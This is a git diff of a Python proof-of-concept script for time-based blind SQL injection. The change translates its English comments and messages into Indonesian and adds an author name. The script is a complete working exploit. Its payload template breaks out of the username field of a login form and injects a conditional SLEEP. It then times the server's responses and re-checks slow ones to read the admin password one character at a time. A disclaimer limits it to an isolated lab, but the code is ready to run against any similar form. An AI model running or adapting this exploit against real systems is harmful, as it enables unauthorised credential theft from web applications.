@@ -2,35 +2,37 @@
 """
 ================================================================================
   Time-Based Blind SQL Injection - Proof of Concept
-  Repository  : sqli-research
-  Author      : [Your Name]
-  Target      : http://target-lab.local/login.php  (Isolated Lab Only)
+  Repositori  : sqli-research
+  Penulis     : Abdillah Abhipraya Abrar
+  Target      : http://target-lab.local/login.php  (Hanya Lab Terisolasi)
   Python      : 3.8+
 
-  DISCLAIMER  : This script is strictly for educational purposes and authorized
-                security research on isolated localhost environments. Unauthorized
-                use against any system you do not own or have explicit written
-                permission to test is illegal and unethical.
+  DISCLAIMER  : Skrip ini dibuat murni untuk keperluan edukasi dan riset
+                keamanan yang diotorisasi pada lingkungan localhost terisolasi.
+                Penggunaan tanpa izin terhadap sistem yang bukan milik Anda
+                adalah tindakan ilegal dan tidak etis.
 ================================================================================
 
-  RESEARCH FOCUS — Anti-Latency "Double Verification" Logic
-  ----------------------------------------------------------
-  Time-Based Blind SQLi relies on measuring server response delay (e.g., SLEEP(3))
-  to infer boolean truths one character at a time. The fundamental challenge in
-  real-world testing is that network jitter, server load spikes, or TCP retransmits
-  can cause an innocent request to exceed the threshold — producing a FALSE POSITIVE.
+  FOKUS RISET — Logika "Double Verification" Anti-Latensi
+  --------------------------------------------------------
+  Time-Based Blind SQLi mengandalkan pengukuran jeda respons server (mis. SLEEP(3))
+  untuk menyimpulkan kebenaran boolean satu karakter dalam satu waktu. Tantangan
+  mendasar dalam pengujian nyata adalah jitter jaringan, lonjakan beban server,
+  atau retransmisi TCP dapat menyebabkan request biasa melampaui ambang batas —
+  menghasilkan FALSE POSITIVE.
 
-  A naive script would silently accept these false positives, corrupting the entire
-  extracted string. This PoC solves that with a "Double Verification" strategy:
+  Skrip yang naif akan diam-diam menerima false positive ini, merusak seluruh
+  string yang diekstrak. PoC ini mengatasi hal tersebut dengan strategi
+  "Double Verification":
 
-    1. PRIMARY REQUEST   — If response time >= THRESHOLD, do NOT immediately confirm.
-    2. VERIFICATION REQUEST — Fire a second, identical payload immediately.
-       - If BOTH requests sleep → genuine SLEEP(3) trigger → character CONFIRMED.
-       - If only the first was slow → network anomaly → character REJECTED.
+    1. REQUEST PRIMER     — Jika waktu respons >= THRESHOLD, JANGAN langsung konfirmasi.
+    2. REQUEST VERIFIKASI — Kirim payload kedua yang identik segera setelahnya.
+       - Jika KEDUA request sleep → trigger SLEEP(3) genuine → karakter TERKONFIRMASI.
+       - Jika hanya yang pertama lambat → anomali jaringan → karakter DITOLAK.
 
-  This dramatically reduces false positives and mirrors the kind of defensive
-  engineering thinking expected in professional security tooling (e.g., sqlmap's
-  --time-sec with adaptive calibration).
+  Ini secara dramatis mengurangi false positive dan mencerminkan cara berpikir
+  rekayasa defensif yang diharapkan dalam tooling keamanan profesional
+  (mis. sqlmap --time-sec dengan kalibrasi adaptif).
 ================================================================================
 """
 
@@ -40,63 +42,64 @@ import time
 import sys
 
 # ──────────────────────────────────────────────────────────────────────────────
-#  CONFIGURATION
+#  KONFIGURASI
 # ──────────────────────────────────────────────────────────────────────────────
 
-# Sanitized target — points to an isolated lab VM/container only.
+# Target yang telah disanitasi — mengarah hanya ke lab VM/container terisolasi.
 URL_TARGET = "http://target-lab.local/login.php"
 
-# The backend query (reconstructed via white-box analysis) wraps the username
-# in parentheses: ... WHERE username=('$username') ...
-# Our payload closes that parenthesis, injects conditional SLEEP, then comments
-# out the remainder of the original query with '#'.
+# Kueri backend (direkonstruksi via analisis white-box) membungkus username
+# dalam tanda kurung: ... WHERE username=('$username') ...
+# Payload kita menutup tanda kurung tersebut, menyuntikkan SLEEP kondisional,
+# lalu mengomentari sisa kueri asli dengan '#'.
 #
-# Payload anatomy:
-#   admin')          → closes the original ('$username'  context
-#   AND IF(...)      → conditional: TRUE  → SLEEP(3), FALSE → 0 (instant)
-#   SELECT SUBSTRING(password, {pos}, 1) → extract one character at position {pos}
-#   FROM users WHERE username='admin'    → scope to the target row
-#   #                                    → MySQL line comment — neutralizes the
-#                                          rest of the original query safely
+# Anatomi payload:
+#   admin')          → menutup konteks ('$username') asli
+#   AND IF(...)      → kondisional: TRUE  → SLEEP(3), FALSE → 0 (instan)
+#   SELECT SUBSTRING(password, {pos}, 1) → ekstrak satu karakter di posisi {pos}
+#   FROM users WHERE username='admin'    → batasi scope ke baris target
+#   #                                    → komentar baris MySQL — menetralisir
+#                                          sisa kueri asli dengan aman
 PAYLOAD_TEMPLATE = (
     "admin') AND IF("
     "(SELECT SUBSTRING(password,{pos},1) FROM users WHERE username='admin')"
     "='{char}', SLEEP(3), 0) #"
 )
 
-# POST parameter names observed in the login form
+# Nama parameter POST yang diamati pada form login
 POST_FIELD_USERNAME = "username"
 POST_FIELD_PASSWORD = "password"
 
 # ──────────────────────────────────────────────────────────────────────────────
-#  TIMING PARAMETERS
+#  PARAMETER TIMING
 # ──────────────────────────────────────────────────────────────────────────────
 
-SLEEP_DURATION   = 3.0   # seconds injected via SLEEP(3)
-THRESHOLD        = 3.0   # seconds — response times >= this trigger verification
-REQUEST_TIMEOUT  = 10    # seconds — hard cap per HTTP request
-MAX_PASSWORD_LEN = 40    # maximum characters to attempt extracting
+SLEEP_DURATION   = 3.0   # detik yang disuntikkan via SLEEP(3)
+THRESHOLD        = 3.0   # detik — waktu respons >= ini memicu verifikasi
+REQUEST_TIMEOUT  = 10    # detik — batas keras per request HTTP
+MAX_PASSWORD_LEN = 40    # jumlah maksimum karakter yang akan dicoba diekstrak
 
-# Character search space — common password charset, ordered by frequency to
-# reduce average requests per character in practice.
+# Ruang pencarian karakter — charset password umum, diurutkan berdasarkan
+# frekuensi untuk mengurangi rata-rata request per karakter dalam praktiknya.
 CHARSET = string.ascii_lowercase + string.digits + string.ascii_uppercase + "!@#$%^&*-_"
 
 
 # ──────────────────────────────────────────────────────────────────────────────
-#  CORE FUNCTIONS
+#  FUNGSI UTAMA
 # ──────────────────────────────────────────────────────────────────────────────
 
 def send_payload(session: requests.Session, payload: str) -> float:
     """
-    Sends a single POST request with the given payload as the username field.
+    Mengirim satu request POST dengan payload yang diberikan sebagai field username.
 
     Returns:
-        elapsed (float): Response time in seconds.
-                         Returns -1.0 on connection error to allow graceful handling.
+        elapsed (float): Waktu respons dalam detik.
+                         Mengembalikan -1.0 saat terjadi error koneksi
+                         agar penanganan kesalahan berjalan dengan baik.
     """
     data = {
         POST_FIELD_USERNAME: payload,
-        POST_FIELD_PASSWORD: "irrelevant",  # password value is never evaluated
+        POST_FIELD_PASSWORD: "irrelevant",  # nilai password tidak pernah dievaluasi
     }
     try:
         start = time.perf_counter()
@@ -104,117 +107,118 @@ def send_payload(session: requests.Session, payload: str) -> float:
         elapsed = time.perf_counter() - start
         return elapsed
     except requests.exceptions.Timeout:
-        # Request exceeded REQUEST_TIMEOUT entirely — treat as inconclusive.
-        print("\n  [!] Request timed out — skipping this candidate.")
+        # Request melampaui REQUEST_TIMEOUT sepenuhnya — anggap tidak konklusif.
+        print("\n  [!] Request timeout — melewati kandidat ini.")
         return -1.0
     except requests.exceptions.ConnectionError as exc:
-        print(f"\n  [!] Connection error: {exc}")
+        print(f"\n  [!] Error koneksi: {exc}")
         return -1.0
 
 
 def verify_character(session: requests.Session, pos: int, char: str) -> bool:
     """
     ─────────────────────────────────────────────────────────────────────────
-    DOUBLE VERIFICATION LOGIC  (core anti-false-positive mechanism)
+    LOGIKA DOUBLE VERIFICATION  (mekanisme inti anti-false-positive)
     ─────────────────────────────────────────────────────────────────────────
 
-    Step 1 — PRIMARY:
-        Send the payload for (pos, char). Measure elapsed time.
-        If elapsed < THRESHOLD  → character is WRONG. Return False immediately.
-        If elapsed >= THRESHOLD → POSSIBLE match. Do NOT confirm yet.
+    Langkah 1 — PRIMER:
+        Kirim payload untuk (pos, char). Ukur waktu yang berlalu.
+        Jika elapsed < THRESHOLD  → karakter SALAH. Kembalikan False langsung.
+        Jika elapsed >= THRESHOLD → KEMUNGKINAN cocok. JANGAN konfirmasi dulu.
 
-    Step 2 — VERIFICATION (only reached when Step 1 is slow):
-        Re-send the IDENTICAL payload immediately.
-        If this second request is ALSO slow (>= THRESHOLD):
-            → The server genuinely executed SLEEP(3) twice.
-            → Character CONFIRMED. Return True.
-        If the second request is FAST:
-            → The first delay was environmental noise (network jitter, GC pause,
-              CPU spike on the server, TCP retransmit, etc.).
-            → Character REJECTED as a false positive. Return False.
+    Langkah 2 — VERIFIKASI (hanya dicapai jika Langkah 1 lambat):
+        Kirim ulang payload yang IDENTIK segera setelahnya.
+        Jika request kedua ini JUGA lambat (>= THRESHOLD):
+            → Server benar-benar mengeksekusi SLEEP(3) dua kali.
+            → Karakter TERKONFIRMASI. Kembalikan True.
+        Jika request kedua CEPAT:
+            → Jeda pertama adalah noise lingkungan (jitter jaringan, jeda GC,
+              lonjakan CPU server, retransmisi TCP, dll.).
+            → Karakter DITOLAK sebagai false positive. Kembalikan False.
 
-    This two-stage gating is the key engineering decision that separates
-    reliable automated extraction from a naive polling loop.
+    Gating dua tahap ini adalah keputusan rekayasa kunci yang memisahkan
+    ekstraksi otomatis yang andal dari sekadar loop polling naif.
     ─────────────────────────────────────────────────────────────────────────
 
     Args:
-        session: Persistent requests.Session (keeps TCP connection alive).
-        pos    : 1-based character position within the target field.
-        char   : Candidate character being tested.
+        session: requests.Session persisten (menjaga koneksi TCP tetap hidup).
+        pos    : Posisi karakter berbasis-1 dalam field target.
+        char   : Karakter kandidat yang sedang diuji.
 
     Returns:
-        True  if character at `pos` is confirmed to be `char`.
-        False otherwise.
+        True  jika karakter di posisi `pos` terkonfirmasi sebagai `char`.
+        False sebaliknya.
     """
     payload = PAYLOAD_TEMPLATE.format(pos=pos, char=char)
 
-    # ── Step 1: Primary request ──────────────────────────────────────────────
+    # ── Langkah 1: Request primer ────────────────────────────────────────────
     elapsed_primary = send_payload(session, payload)
 
     if elapsed_primary < 0:
-        # Connection-level error — skip candidate
+        # Error di level koneksi — lewati kandidat ini
         return False
 
     if elapsed_primary < THRESHOLD:
-        # Fast response → IF condition was FALSE → wrong character
+        # Respons cepat → kondisi IF bernilai FALSE → karakter salah
         return False
 
-    # ── Slow primary response: enter verification stage ──────────────────────
-    print(f"\n  [~] Slow response ({elapsed_primary:.2f}s) detected for '{char}' "
-          f"at pos {pos}. Running verification...", end="", flush=True)
+    # ── Respons primer lambat: masuk tahap verifikasi ────────────────────────
+    print(f"\n  [~] Respons lambat ({elapsed_primary:.2f}s) terdeteksi untuk '{char}' "
+          f"di pos {pos}. Menjalankan verifikasi...", end="", flush=True)
 
-    # ── Step 2: Verification request ─────────────────────────────────────────
+    # ── Langkah 2: Request verifikasi ────────────────────────────────────────
     elapsed_verify = send_payload(session, payload)
 
     if elapsed_verify < 0:
-        print(" ✗ (connection error during verification)")
+        print(" ✗ (error koneksi saat verifikasi)")
         return False
 
     if elapsed_verify >= THRESHOLD:
-        # Both requests were slow → genuine SLEEP trigger
-        print(f" ✓ CONFIRMED (verify: {elapsed_verify:.2f}s)")
+        # Kedua request lambat → trigger SLEEP genuine
+        print(f" ✓ TERKONFIRMASI (verify: {elapsed_verify:.2f}s)")
         return True
     else:
-        # Only the first was slow → false positive discarded
-        print(f" ✗ FALSE POSITIVE discarded (verify: {elapsed_verify:.2f}s)")
+        # Hanya yang pertama lambat → false positive dibuang
+        print(f" ✗ FALSE POSITIVE dibuang (verify: {elapsed_verify:.2f}s)")
         return False
 
 
 def extract_password(session: requests.Session) -> str:
     """
-    Iterates over each character position and tests each candidate in CHARSET.
-    Stops early when no character matches a position (end of string reached).
+    Mengiterasi setiap posisi karakter dan menguji setiap kandidat dalam CHARSET.
+    Berhenti lebih awal ketika tidak ada karakter yang cocok di suatu posisi
+    (menandakan akhir string telah tercapai).
 
     Returns:
-        The extracted password string (may be partial if MAX_PASSWORD_LEN hit).
+        String password yang diekstrak (bisa parsial jika MAX_PASSWORD_LEN tercapai).
     """
     extracted = ""
 
-    print("\n[*] Starting password extraction via Time-Based Blind SQLi")
+    print("\n[*] Memulai ekstraksi password via Time-Based Blind SQLi")
     print(f"    Target  : {URL_TARGET}")
-    print(f"    Charset : {len(CHARSET)} characters")
+    print(f"    Charset : {len(CHARSET)} karakter")
     print(f"    Sleep   : {SLEEP_DURATION}s  |  Threshold : {THRESHOLD}s")
-    print(f"    Max len : {MAX_PASSWORD_LEN} characters\n")
+    print(f"    Maks    : {MAX_PASSWORD_LEN} karakter\n")
     print("─" * 60)
 
     for pos in range(1, MAX_PASSWORD_LEN + 1):
         char_found = False
 
-        print(f"[*] Probing position {pos:02d}...", end="", flush=True)
+        print(f"[*] Menyelidiki posisi {pos:02d}...", end="", flush=True)
 
         for char in CHARSET:
             if verify_character(session, pos, char):
                 extracted += char
                 char_found = True
-                print(f"\n[+] Position {pos:02d} → '{char}'  |  Extracted so far: '{extracted}'")
-                break  # Move to next position
+                print(f"\n[+] Posisi {pos:02d} → '{char}'  |  Hasil ekstraksi: '{extracted}'")
+                break  # Lanjut ke posisi berikutnya
             else:
-                # Print progress dots without newline for compact output
+                # Cetak titik kemajuan tanpa baris baru untuk output yang ringkas
                 print(".", end="", flush=True)
 
         if not char_found:
-            # No character in CHARSET matched → end of string reached
-            print(f"\n[*] No match at position {pos} — end of field reached.")
+            # Tidak ada karakter dalam CHARSET yang cocok → akhir string tercapai
+            print(f"\n[*] Tidak ada kecocokan di posisi {pos} — akhir field tercapai.")
             break
 
     return extracted
@@ -227,26 +231,27 @@ def extract_password(session: requests.Session) -> str:
 def main():
     print("=" * 60)
     print("  Time-Based Blind SQLi PoC — sqli-research")
-    print("  [EDUCATIONAL USE / AUTHORIZED LAB ONLY]")
+    print("  [PENGGUNAAN EDUKASI / LAB TEROTORISASI SAJA]")
     print("=" * 60)
 
-    # Use a Session to reuse the underlying TCP connection across requests,
-    # which reduces per-request overhead and makes timing baselines more stable.
+    # Gunakan Session untuk menggunakan ulang koneksi TCP yang mendasarinya
+    # antar request, yang mengurangi overhead per-request dan membuat
+    # baseline timing lebih stabil.
     with requests.Session() as session:
         password = extract_password(session)
 
     print("\n" + "─" * 60)
     if password:
-        print(f"[✓] Extraction complete. Password: '{password}'")
+        print(f"[✓] Ekstraksi selesai. Password: '{password}'")
     else:
-        print("[!] Extraction yielded no results. Check connectivity and payload.")
+        print("[!] Ekstraksi tidak menghasilkan apapun. Periksa konektivitas dan payload.")
     print("─" * 60)
-    print("\n[*] Done.\n")
+    print("\n[*] Selesai.\n")
 
 
 if __name__ == "__main__":
     try:
         main()
     except KeyboardInterrupt:
-        print("\n\n[!] Interrupted by user. Exiting.")
+        print("\n\n[!] Dihentikan oleh pengguna. Keluar.")
         sys.exit(0)
